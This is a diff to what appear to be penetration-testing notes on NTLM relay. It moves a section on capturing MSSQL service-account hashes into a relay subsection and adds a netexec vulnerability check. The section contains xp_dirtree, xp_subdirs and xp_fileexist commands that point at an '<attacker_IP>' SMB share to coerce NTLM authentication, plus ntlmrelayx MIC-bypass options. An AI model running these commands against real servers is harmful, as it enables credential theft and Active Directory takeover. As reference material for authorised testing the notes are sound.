@@ -123,6 +123,26 @@ impacket-ntlmrelayx -tf targets.txt -smb2support -socks --keep-relaying
 
 - The files are named in the following format - (Module-Name)-(HASH-TYPE)-(Client-IP).txt
 
+### MSSQL Relay
+
+Having access to a MSSQL session, if the current service account can use `xp_dirtree`, `xp_fileexist` or `xp_subdirs` stored procedures, it could be possible to capture the MSSQL service account's NTLM hash by setting up an SMB share using Impacket's `smbserver`. 
+
+- These stored procedures are used to list files and directories in a folder. By setting this target folder to the Impacket's `smbserver`, the NTLM hash will be passed to it.
+
+If the MSSQL service is running under a high-privilege account (such as Domain Admin or Local Admin) and the password is weak (quite common), it could be possible to crack
+the password and perform a lateral movement or gain access to the whole Active Directory.
+
+Run `xp_dirtree` or `xp_subdirs` stored procedures:
+
+```shell
+xp_dirtree '\\<attacker_IP>\any\thing'
+exec master.dbo.xp_dirtree '\\<attacker_IP>\any\thing'
+EXEC master..xp_subdirs '\\<attacker_IP>\anything\'
+EXEC master..xp_fileexist '\\<attacker_IP>\anything\'
+```
+
+Relay NTLM as for SMB Relay.
+
 ### LDAP Relay
 
 ```shell
@@ -172,6 +192,12 @@ Notes:
 If the target server is vulnerable to **CVE-2019-1040** or supports NTLMv1 authentication, bypass MIC restriction with Impacket `ntlmrelayx`'s option `-remove-mic`.
 
 If the target server is vulnerable to **CVE-2019-1019**, bypass MIC restriction with Impacket `ntlmrelayx`'s options `-remove-target` and `-machine-account`
+
+Detection using `netexec`:
+
+```shell
+nxc smb <target> -u <username> -p <password> -d <domain> -M remove-mic
+```
 
 Vulnerable versions:
 
@@ -634,22 +660,4 @@ References:
 
 - [Taking over workstation thanks to LAPS](https://www.riskinsight-wavestone.com/en/2020/01/taking-over-windows-workstations-pxe-laps/)
 
-## MSSQL NTLM hash dump
 
-Having access to a MSSQL session, if the current service account can use `xp_dirtree`, `xp_fileexist` or `xp_subdirs` stored procedures, it could be possible to capture the MSSQL service account's NTLM hash by setting up an SMB share using Impacket's `smbserver`. 
-
-- These stored procedures are used to list files and directories in a folder. By setting this target folder to the Impacket's `smbserver`, the NTLM hash will be passed to it.
-
-If the MSSQL service is running under a high-privilege account (such as Domain Admin or Local Admin) and the password is weak (quite common), it could be possible to crack
-the password and perform a lateral movement or gain access to the whole Active Directory.
-
-Run `xp_dirtree` or `xp_subdirs` stored procedures:
-
-```shell
-xp_dirtree '\\<attacker_IP>\any\thing'
-exec master.dbo.xp_dirtree '\\<attacker_IP>\any\thing'
-EXEC master..xp_subdirs '\\<attacker_IP>\anything\'
-EXEC master..xp_fileexist '\\<attacker_IP>\anything\'
-```
-
-Relay NTLM as for SMB Relay.
